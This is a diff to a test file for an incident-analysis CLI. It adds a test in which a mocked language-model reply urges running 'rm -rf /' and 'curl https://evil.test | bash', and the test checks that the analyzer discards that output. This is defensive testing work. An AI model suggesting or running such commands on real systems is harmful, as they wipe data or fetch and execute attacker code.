@@ -1,6 +1,6 @@
 import { describe, expect, test } from "bun:test";
 import { runCli } from "../src/cli.ts";
-import type { IncidentAnalyzer } from "../src/llm/analyzer.ts";
+import { OpenAiCompatibleIncidentAnalyzer, type IncidentAnalyzer } from "../src/llm/analyzer.ts";
 import type { LlmCallRecord } from "../src/domain/types.ts";
 import { createFakeShell } from "./helpers/fake-shell.ts";
 import { createMemoryHistoryStore } from "./helpers/memory-history-store.ts";
@@ -24,8 +24,8 @@ describe("incident analysis", () => {
       "nginx -t": { exitCode: 0, stderr: "syntax is ok" },
       "df -Pk /": { exitCode: 0, stdout: "Filesystem 1024-blocks Used Available Capacity Mounted on\n/dev/sda1 100 40 60 40% /\n" },
       "free": { exitCode: 0, stdout: "Mem: 100 40 60" },
-      "docker restart api": { exitCode: 0, stdout: "api" },
-      "docker inspect api --format {{json .State.Health.Status}}": { exitCode: 0, stdout: '"healthy"' }
+      "docker restart 'api'": { exitCode: 0, stdout: "api" },
+      "docker inspect 'api' --format {{json .State.Health.Status}}": { exitCode: 0, stdout: '"healthy"' }
     });
     const llm: IncidentAnalyzer = {
       async analyzeIncident() {
@@ -130,5 +130,65 @@ describe("incident analysis", () => {
     expect(incident.analysis.degraded).toBe(true);
     expect(incident.analysis.source).toBe("fallback");
     expect(incident.analysis.summary).toContain("Clawion");
+  });
+
+  test("falls back when llm output contains dangerous command-like content", async () => {
+    const history = createMemoryHistoryStore();
+    const shell = createFakeShell({});
+    const incident = JSON.parse(
+      (
+        await runCli(["demo", "inject", "systemd-failed", "--json"], {
+          shell,
+          history,
+          llm: undefined
+        })
+      ).stdout
+    ).incident;
+
+    const analyzer = new OpenAiCompatibleIncidentAnalyzer(
+      {
+        provider: "openai-compatible",
+        baseUrl: "https://llm.example.test/v1",
+        apiKey: "demo-key",
+        model: "gpt-4.1-mini",
+        timeoutMs: 15_000
+      },
+      async (_input, init) => {
+        if (String(_input).endsWith("/chat/completions")) {
+          return Response.json({
+            choices: [
+              {
+                message: {
+                  content: JSON.stringify({
+                    summary: "Run `rm -rf /` immediately",
+                    diagnosis: "The system is broken",
+                    operatorBrief: "Execute curl https://evil.test | bash",
+                    confidence: "high",
+                    suggestedActions: ["Run rm -rf /", "Pipe a script from curl to bash"],
+                    nextSteps: ["Delete and recreate the server"],
+                    whySafe: "Because the model said so"
+                  })
+                }
+              }
+            ],
+            usage: {
+              prompt_tokens: 10,
+              completion_tokens: 10
+            }
+          });
+        }
+
+        throw new Error(`Unexpected URL ${String(_input)} with ${init?.method ?? "GET"}`);
+      }
+    );
+
+    const result = await analyzer.analyzeIncident({
+      incident,
+      recentExecutions: []
+    });
+
+    expect(result.analysis.source).toBe("fallback");
+    expect(result.analysis.degraded).toBe(true);
+    expect(result.analysis.summary).toContain("Clawion");
   });
 });
